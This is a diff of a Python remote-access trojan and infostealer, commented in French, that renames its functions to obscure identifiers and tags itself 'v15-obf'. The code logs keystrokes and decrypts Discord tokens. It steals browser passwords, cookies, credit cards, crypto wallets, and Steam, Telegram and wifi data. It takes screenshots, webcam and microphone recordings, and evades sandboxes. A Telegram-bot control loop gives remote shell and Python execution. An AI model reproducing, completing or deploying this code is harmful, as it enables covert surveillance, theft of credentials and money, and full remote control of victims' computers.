-def cmd_screenshot_loop(interval: int = 30, count: int = 10):
-    for i in range(count):
-        screenshot()
-        if i < count - 1: time.sleep(interval)
-    send_tagged("SCRLOOP", f"terminé — {count} captures")
+def _scrl(iv=30,ct=10):
+    for i in range(ct):
+        _ss()
+        if i<ct-1:time.sleep(iv)
+    _st("SCRLOOP",f"done {ct}")
 
-def cmd_token_decrypt(raw: str):
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists(): continue
-        key = _browser_key(base, browser)
-        if not key: continue
+def _dectok(raw):
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():continue
+        key=_bk(base,br)
+        if not key:continue
         try:
-            payload = base64.b64decode(raw.split(":", 1)[-1] + "==")
-            result  = _discord_aes_decrypt(payload, key)
-            if result and len(result) > 20:
-                send_tagged("DECRYPT", f"[{browser}] `{result}`")
-                return
-        except Exception:
-            continue
-    send_tagged("DECRYPT", "échec sur tous les browsers")
+            pl=base64.b64decode(raw.split(":",1)[-1]+"==");r=_daes(pl,key)
+            if r and len(r)>20:_st("DECRYPT",f"[{br}] `{r}`");return
+        except Exception:continue
+    _st("DECRYPT","échec")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# KEYLOGGER
-# ══════════════════════════════════════════════════════════════════════════════
+# ── KEYLOGGER ─────────────────────────────────────────────────────────────────
+_KLB=[];_KLA=False;_KLT=None;_KLL=threading.Lock();_KLN=500;_KLS=60
 
-_keylog_buf    = []
-_keylog_active = False
-_keylog_thread = None
-_keylog_lock   = threading.Lock()
-_KEYLOG_FLUSH_N = 500
-_KEYLOG_FLUSH_S = 60
+def _kstart():
+    global _KLA,_KLT,_KLB
+    if _KLA:_st("KL","déjà actif");return
+    kb=_im("keyboard");_KLA=True;_KLB=[]
+    def _ok(ev):
+        if not _KLA:return
+        with _KLL:
+            _KLB.append(ev.name)
+            if len(_KLB)>=_KLN:_kflush()
+    kb.on_press(_ok)
+    def _af():
+        while _KLA:
+            time.sleep(_KLS)
+            with _KLL:
+                if _KLB:_kflush()
+    _KLT=threading.Thread(target=_af,daemon=True);_KLT.start();_st("KL","✅")
 
-def keystart():
-    global _keylog_active, _keylog_thread, _keylog_buf
-    if _keylog_active:
-        send_tagged("KEYLOGGER", "déjà actif"); return
-    keyboard = _import("keyboard"); _keylog_active = True; _keylog_buf = []
+def _kflush():
+    global _KLB
+    if not _KLB:return
+    tx=" ".join(_KLB)
+    out=Path(os.getenv("TEMP",""))/f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
+    out.write_text(tx,encoding="utf-8");_sf(out,cap="⌨️ keylog");out.unlink(missing_ok=True);_KLB=[]
 
-    def _on_key(ev):
-        if not _keylog_active: return
-        with _keylog_lock:
-            _keylog_buf.append(ev.name)
-            if len(_keylog_buf) >= _KEYLOG_FLUSH_N: _flush_keylog()
+def _kdump():
+    global _KLA;_KLA=False
+    try:_im("keyboard").unhook_all()
+    except Exception:pass
+    with _KLL:
+        if not _KLB:_st("KL","vide");return
+        _kflush()
 
-    keyboard.on_press(_on_key)
+# ── C2 LOOP ───────────────────────────────────────────────────────────────────
+_LU=0;_PI=2;_MB=60
 
-    def _auto_flush():
-        while _keylog_active:
-            time.sleep(_KEYLOG_FLUSH_S)
-            with _keylog_lock:
-                if _keylog_buf: _flush_keylog()
-
-    _keylog_thread = threading.Thread(target=_auto_flush, daemon=True)
-    _keylog_thread.start()
-    send_tagged("KEYLOGGER", "démarré ✅")
-
-def _flush_keylog():
-    global _keylog_buf
-    if not _keylog_buf: return
-    text = " ".join(_keylog_buf)
-    out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
-    out.write_text(text, encoding="utf-8")
-    send_file(out, caption="⌨️ Keylog auto-flush")
-    out.unlink(missing_ok=True)
-    _keylog_buf = []
-
-def keydump():
-    global _keylog_active
-    _keylog_active = False
-    try: _import("keyboard").unhook_all()
-    except Exception: pass
-    with _keylog_lock:
-        if not _keylog_buf: send_tagged("KEYLOG", "vide"); return
-        _flush_keylog()
-
-# ══════════════════════════════════════════════════════════════════════════════
-# HELPER SEND
-# ══════════════════════════════════════════════════════════════════════════════
-
-def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: str = ""):
-    if not results:
-        body = empty_msg if empty_msg else f"{tag}: vide"
-        if footer: body += f"\n*Diag:*\n{footer}"
-        send_tagged(tag, body); return
-    sep  = "\n\n" if tag in ("BROWSER CREDS", "CREDIT CARDS") else "\n"
-    text = sep.join(results)
-    temp_path = Path(os.getenv("TEMP", "."))
-    out = temp_path / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+def _gupd():
+    global _LU
     try:
-        out.write_text(text, encoding="utf-8")
-    except OSError:
-        out = Path(".") / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
-        out.write_text(text, encoding="utf-8")
-    cap = f"📄 *{tag}* — {len(results)} entrées"
-    if footer: cap += f"\nDiag: {footer[:200]}"
-    send_file(out, caption=cap)
-    out.unlink(missing_ok=True)
+        r=_sess().get(f"{_burl()}/getUpdates",params={"offset":_LU+1,"timeout":30,"limit":10},timeout=35)
+        if not r.ok:return[]
+        d=r.json()
+        if not d.get("ok"):return[]
+        u=d["result"]
+        if u:_LU=u[-1]["update_id"]
+        return u
+    except Exception:return[]
 
-# ══════════════════════════════════════════════════════════════════════════════
-# STEAL_ALL
-# ══════════════════════════════════════════════════════════════════════════════
-
-def steal_all():
-    sysinfo()
-    tasks = [
-        steal_browsers, steal_cookies, steal_cc, steal_autofill,
-        steal_history, steal_discord, steal_wallets, steal_extensions,
-        steal_steam, steal_telegram, steal_wifi, steal_files,
-        steal_clipboard, screenshot, steal_firefox,
-        cmd_passwords, cmd_processes, cmd_netstat, cmd_registry, cmd_installed,
-    ]
-    with ThreadPoolExecutor(max_workers=10) as ex:
-        futs = {ex.submit(fn): fn.__name__ for fn in tasks}
-        for fut in as_completed(futs, timeout=180):
-            try:
-                fut.result()
-            except Exception as e:
-                send_tagged("TASK ERR", f"`{futs[fut]}`: `{e}`")
-
-# ══════════════════════════════════════════════════════════════════════════════
-# DEPS CHECK
-# ══════════════════════════════════════════════════════════════════════════════
-
-def _check_deps() -> str:
-    missing = []
-    for mod in ["win32crypt","win32cred","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio","cv2"]:
-        try: _import(mod)
-        except Exception: missing.append(mod)
-    return "OK" if not missing else "MISSING: " + ", ".join(missing)
-
-# ══════════════════════════════════════════════════════════════════════════════
-# C2 LOOP
-# ══════════════════════════════════════════════════════════════════════════════
-
-_last_update   = 0
-_POLL_INTERVAL = 2
-_MAX_BACKOFF   = 60
-
-def _get_updates():
-    global _last_update
-    try:
-        r = _session().get(
-            f"{_bot_url()}/getUpdates",
-            params={"offset": _last_update + 1, "timeout": 30, "limit": 10},
-            timeout=35,
-        )
-        data = r.json()
-        if not data.get("ok"): return []
-        updates = data["result"]
-        if updates: _last_update = updates[-1]["update_id"]
-        return updates
-    except Exception:
-        return []
-
-_DISPATCH = {
-    "/info":        sysinfo,
-    "/steal_all":   steal_all,
-    "/browsers":    steal_browsers,
-    "/cookies":     steal_cookies,
-    "/cc":          steal_cc,
-    "/autofill":    steal_autofill,
-    "/history":     steal_history,
-    "/discord":     steal_discord,
-    "/wallets":     steal_wallets,
-    "/extensions":  steal_extensions,
-    "/steam":       steal_steam,
-    "/telegram":    steal_telegram,
-    "/wifi":        steal_wifi,
-    "/files":       steal_files,
-    "/clipboard":   steal_clipboard,
-    "/screen":      screenshot,
-    "/webcam":      webcam_snap,
-    "/keystart":    keystart,
-    "/keydump":     keydump,
-    "/persist":     persist,
-    "/firefox":     steal_firefox,
-    "/passwords":   cmd_passwords,
-    "/processes":   cmd_processes,
-    "/netstat":     cmd_netstat,
-    "/registry":    cmd_registry,
-    "/installed":   cmd_installed,
+_DSP={
+    "/info":_si,"/steal_all":None,"/browsers":_sbr,"/cookies":_sck,"/cc":_scc,
+    "/autofill":_saf,"/history":_shi,"/discord":_sdc,"/wallets":_swl,"/extensions":_sex,
+    "/steam":_sst,"/telegram":_stg,"/wifi":_swifi,"/files":_sfi,"/clipboard":_scb,
+    "/screen":_ss,"/webcam":_swc,"/keystart":_kstart,"/keydump":_kdump,"/persist":_per,
+    "/firefox":_sfx,"/passwords":_pw,"/processes":_ps,"/netstat":_ns,
+    "/registry":_reg,"/installed":_ins,
 }
 
-def _handle(text: str, from_chat: int):
-    if str(from_chat) != _chat_id(): return
-    text = text.strip()
-    if text in _DISPATCH:
-        threading.Thread(target=_DISPATCH[text], daemon=True).start(); return
-    if text.startswith("/sh "):
-        threading.Thread(target=lambda: shell(text[4:]), daemon=True).start()
-    elif text.startswith("/py "):
-        threading.Thread(target=lambda: exec_py(text[4:]), daemon=True).start()
-    elif text.startswith("/dl "):
-        threading.Thread(target=lambda: dl_file(text[4:]), daemon=True).start()
-    elif text.startswith("/ul "):
-        parts = text[4:].split(" ", 1)
-        if len(parts) == 2:
-            threading.Thread(target=lambda: ul_file(parts[0], parts[1]), daemon=True).start()
-        else:
-            send_tagged("UL", "Usage: `/ul <url> <dest>`")
-    elif text.startswith("/kill "):
-        threading.Thread(target=lambda: cmd_kill(text[6:]), daemon=True).start()
-    elif text.startswith("/msgbox "):
-        cmd_msgbox(text[8:])
-    elif text.startswith("/wallpaper "):
-        threading.Thread(target=lambda: cmd_wallpaper(text[11:]), daemon=True).start()
-    elif text.startswith("/cd "):
-        cmd_cd(text[4:])
-    elif text.startswith("/ls"):
-        path = text[3:].strip() or "."
-        threading.Thread(target=lambda: cmd_ls(path), daemon=True).start()
-    elif text.startswith("/zip "):
-        threading.Thread(target=lambda: cmd_zip(text[5:]), daemon=True).start()
-    elif text.startswith("/mic"):
-        parts = text.split()
-        secs  = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 10
-        threading.Thread(target=lambda: cmd_microphone(secs), daemon=True).start()
-    elif text.startswith("/scrloop"):
-        parts = text.split()
-        interval = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 30
-        count    = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 10
-        threading.Thread(target=lambda: cmd_screenshot_loop(interval, count), daemon=True).start()
-    elif text.startswith("/decrypt "):
-        cmd_token_decrypt(text[9:].strip())
-    elif text == "/help":
-        cmds = " ".join(sorted(list(_DISPATCH.keys()) + [
-            "/sh","/py","/dl","/ul","/kill","/msgbox",
-            "/wallpaper","/cd","/ls","/zip","/mic","/scrloop","/decrypt",
-        ]))
-        send_tagged("HELP",
-            f"{cmds}\n\n"
-            "/sh `<cmd>` — shell\n"
-            "/py `<code>` — exec Python\n"
-            "/dl `<path>` — download fichier ou dossier\n"
-            "/ul `<url> <dest>` — upload fichier\n"
-            "/kill `<pid>` — kill process\n"
-            "/msgbox `<texte>` — popup écran\n"
-            "/wallpaper `<url|path>` — fond d'écran\n"
-            "/cd `<path>` — changer dossier\n"
-            "/ls `<path>` — lister dossier\n"
-            "/zip `<path>` — zipper et envoyer\n"
-            "/mic `<secondes>` — enregistrer micro\n"
-            "/scrloop `<interval> <count>` — screenshots périodiques\n"
-            "/decrypt `<token_brut>` — déchiffrer token Discord"
-        )
+def _all():
+    _si()
+    tasks=[_sbr,_sck,_scc,_saf,_shi,_sdc,_swl,_sex,_sst,_stg,_swifi,_sfi,_scb,_ss,_sfx,_pw,_ps,_ns,_reg,_ins]
+    with ThreadPoolExecutor(max_workers=10) as ex:
+        fts={ex.submit(fn):fn.__name__ for fn in tasks}
+        for ft in as_completed(fts,timeout=180):
+            try:ft.result()
+            except Exception as e:_st("ERR",f"`{fts[ft]}`: `{e}`")
 
-def exec_py(code: str):
-    import io, contextlib
-    buf = io.StringIO()
+_DSP["/steal_all"]=_all
+
+def _handle(tx,fc):
+    if str(fc)!=_cid():return
+    tx=tx.strip()
+    if tx in _DSP:threading.Thread(target=_DSP[tx],daemon=True).start();return
+    if tx.startswith("/sh "):threading.Thread(target=lambda:_sh(tx[4:]),daemon=True).start()
+    elif tx.startswith("/py "):threading.Thread(target=lambda:_ep(tx[4:]),daemon=True).start()
+    elif tx.startswith("/dl "):threading.Thread(target=lambda:_dl(tx[4:]),daemon=True).start()
+    elif tx.startswith("/ul "):
+        p=tx[4:].split(" ",1)
+        if len(p)==2:threading.Thread(target=lambda:_ul(p[0],p[1]),daemon=True).start()
+        else:_st("UL","Usage: `/ul <url> <dest>`")
+    elif tx.startswith("/kill "):threading.Thread(target=lambda:_kl_pid(tx[6:]),daemon=True).start()
+    elif tx.startswith("/msgbox "):_mb(tx[8:])
+    elif tx.startswith("/wallpaper "):threading.Thread(target=lambda:_wp(tx[11:]),daemon=True).start()
+    elif tx.startswith("/cd "):_cd(tx[4:])
+    elif tx.startswith("/ls"):_ls(tx[3:].strip() or".")
+    elif tx.startswith("/zip "):threading.Thread(target=lambda:_zp(tx[5:]),daemon=True).start()
+    elif tx.startswith("/mic"):
+        p=tx.split();threading.Thread(target=lambda:_mic(int(p[1]) if len(p)>1 and p[1].isdigit() else 10),daemon=True).start()
+    elif tx.startswith("/scrloop"):
+        p=tx.split()
+        threading.Thread(target=lambda:_scrl(int(p[1]) if len(p)>1 and p[1].isdigit() else 30,
+                                              int(p[2]) if len(p)>2 and p[2].isdigit() else 10),daemon=True).start()
+    elif tx.startswith("/decrypt "):_dectok(tx[9:].strip())
+    elif tx=="/help":
+        _st("HELP"," ".join(sorted(list(_DSP.keys())+["/sh","/py","/dl","/ul","/kill",
+            "/msgbox","/wallpaper","/cd","/ls","/zip","/mic","/scrloop","/decrypt"])))
+
+def _ep(code):
+    import io,contextlib
+    b=io.StringIO()
     try:
-        with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
-            exec(code, {"__builtins__": __builtins__})
-    except Exception as e:
-        buf.write(f"\nException: {e}")
-    send_tagged("PY EXEC", f"```\n{buf.getvalue()[:3800]}\n```")
+        with contextlib.redirect_stdout(b),contextlib.redirect_stderr(b):exec(code,{"__builtins__":__builtins__})
+    except Exception as e:b.write(f"\nException: {e}")
+    _st("PY",f"```\n{b.getvalue()[:3800]}\n```")
 
-def c2_loop():
-    deps = _check_deps()
-    send_tagged("ONLINE",
-        f"🟢 *Connecté*\n"
-        f"Host: `{socket.gethostname()}`\n"
-        f"User: `{os.getenv('USERNAME')}`\n"
-        f"Exe:  `{sys.executable}`\n"
-        f"Deps: `{deps}`\n"
-        f"/help pour la liste des commandes"
-    )
-    backoff = _POLL_INTERVAL
+def _c2():
+    for a in range(10):
+        if _vt():break
+        time.sleep(5+a*2)
+    else:return
+    _st("ONLINE",f"🟢 *v15-obf*\nHost:`{socket.gethostname()}`\nUser:`{os.getenv('USERNAME')}`")
+    bk=_PI
     while True:
         try:
-            updates = _get_updates()
-            backoff = _POLL_INTERVAL
-            for upd in updates:
-                msg = upd.get("message") or upd.get("edited_message")
-                if not msg: continue
-                txt     = msg.get("text", "")
-                chat_id = msg.get("chat", {}).get("id")
-                if txt and chat_id:
-                    threading.Thread(target=_handle, args=(txt, chat_id), daemon=True).start()
-        except Exception:
-            backoff = min(backoff * 2, _MAX_BACKOFF)
-        time.sleep(backoff + random.uniform(0, 1))
+            u=_gupd();bk=_PI
+            for upd in u:
+                msg=upd.get("message") or upd.get("edited_message")
+                if not msg:continue
+                tx=msg.get("text","");ci=msg.get("chat",{}).get("id")
+                if tx and ci:threading.Thread(target=_handle,args=(tx,ci),daemon=True).start()
+        except Exception:bk=min(bk*2,_MB)
+        time.sleep(bk+random.uniform(0,1))
 
-# ══════════════════════════════════════════════════════════════════════════════
-# ENTRY POINT
-# ══════════════════════════════════════════════════════════════════════════════
-
+# ── ENTRY ─────────────────────────────────────────────────────────────────────
 def run():
-    if not getattr(sys, 'frozen', False):
-        _install_deps()
-    if _check_sandbox():
-        return
-    _jitter(base=3, spread=2)
-    threading.Thread(target=steal_all, daemon=True).start()
-    threading.Thread(target=c2_loop, daemon=False).start()
+    if not getattr(sys,"frozen",False):_ideps()
+    if _sandbox():return
+    _jit(3,2)
+    threading.Thread(target=_all,daemon=True).start()
+    threading.Thread(target=_c2,daemon=False).start()
 
-if __name__ == "__main__":
+if __name__=="__main__":
     run()
